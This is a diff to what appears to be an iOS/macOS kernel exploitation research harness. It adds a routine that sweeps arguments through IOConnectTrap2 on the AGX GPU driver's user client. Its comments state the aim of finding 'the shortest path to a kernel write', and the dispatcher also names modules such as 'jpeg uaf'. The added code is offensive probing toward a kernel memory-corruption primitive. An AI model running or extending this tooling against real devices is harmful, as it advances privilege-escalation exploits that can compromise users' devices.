@@ -4141,6 +4141,71 @@ NSString *ModSelectorFuzz(void) {
     return out;
 }
 
+// ---- drill AGXAcceleratorG13P_B0 type=1 selector 4 -------------------------
+// The fuzzer found the one argument-dependent selector on the whole surface:
+// IOConnectTrap2(AGXAcceleratorG13P_B0, type=1, sel=4, arg) returns kr=0xe for
+// args 2,3,4,7,8,0x10 and one of the boring codes for the rest - i.e. the
+// driver READS the argument we hand it, which nothing else on the surface does.
+// 0xe is not a standard IOKit code, so it is a driver-specific status.
+//
+// IOConnectTrap2 gives two raw 64-bit scalars with no marshalling, so if this
+// selector turns out to take an offset, a length or an index, it is the shortest
+// path to a kernel write we have found.  This maps arg -> code across the whole
+// range, for selector 4 and its neighbours, and also with the second argument
+// held at a fixed value to see whether the two arguments are independent.
+NSString *ModAGXSel4(void) {
+    NSMutableString *out = [NSMutableString string];
+    IOConnectTrap2_fn t2 = (IOConnectTrap2_fn)dlsym(RTLD_DEFAULT,
+                                                    "IOConnectTrap2");
+    if (!t2) { [out appendString:@"IOConnectTrap2 not resolvable\n"]; return out; }
+
+    uint32_t type = 0;
+    io_connect_t c = gpu_open_agx(&type);
+    if (!c) { [out appendString:@"AGX user client not openable\n"]; return out; }
+    [out appendFormat:@"AGXAccelerator conn=0x%x type=%u\n", c, type];
+
+    // 1. full argument sweep on selector 4, second argument fixed at 0
+    [out appendString:@"sel=4, arg0 sweep (arg1=0):\n"];
+    const uint64_t sweep[] = {0, 1, 2, 3, 4, 5, 6, 7, 8, 9, 0x10, 0x1f, 0x20,
+                              0x40, 0x7f, 0x80, 0xff, 0x100, 0x1ff, 0x1000,
+                              0x10000, 0x100000, 0x1000000, 0x7fffffff,
+                              0x80000000, 0xffffffffffffffffULL};
+    const int ns = 26;
+    for (int i = 0; i < ns; i++) {
+        kern_return_t kr = t2(c, 4, sweep[i], 0);
+        [out appendFormat:@"  a0=%#llx -> kr=%#x\n",
+            (unsigned long long)sweep[i], kr];
+    }
+
+    // 2. the same selector with the second argument swept, first fixed
+    [out appendString:@"sel=4, arg1 sweep (arg0=2):\n"];
+    for (int i = 0; i < ns; i++) {
+        kern_return_t kr = t2(c, 4, 2, sweep[i]);
+        [out appendFormat:@"  a1=%#llx -> kr=%#x\n",
+            (unsigned long long)sweep[i], kr];
+    }
+
+    // 3. neighbours of selector 4, for comparison
+    [out appendString:@"selectors 0..16 with (2,2):\n"];
+    for (uint32_t sel = 0; sel < 17; sel++) {
+        kern_return_t kr = t2(c, sel, 2, 2);
+        [out appendFormat:@"  sel=%2u -> kr=%#x\n", sel, kr];
+    }
+
+    // 4. both arguments together, looking for a pair that changes the code
+    [out appendString:@"sel=4, both args swept together:\n"];
+    for (int i = 0; i < ns; i++) {
+        kern_return_t kr = t2(c, 4, sweep[i], sweep[i]);
+        if (kr != (kern_return_t)0xe && kr != KERN_SUCCESS &&
+            kr != 0xe00002c2 && kr != 0xe00002c0 && kr != 0xe00002bd)
+            [out appendFormat:@"  both=%#llx -> kr=%#x\n",
+                (unsigned long long)sweep[i], kr];
+    }
+    IOServiceClose(c);
+    [out appendString:@"agx sel4 done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -4206,6 +4271,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"gpu conn"])           return ModGPUConnFind();
     if ([name hasPrefix:@"agx trap"])           return ModAGXTrap();
     if ([name hasPrefix:@"selector fuzz"])      return ModSelectorFuzz();
+    if ([name hasPrefix:@"agx sel4"])           return ModAGXSel4();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
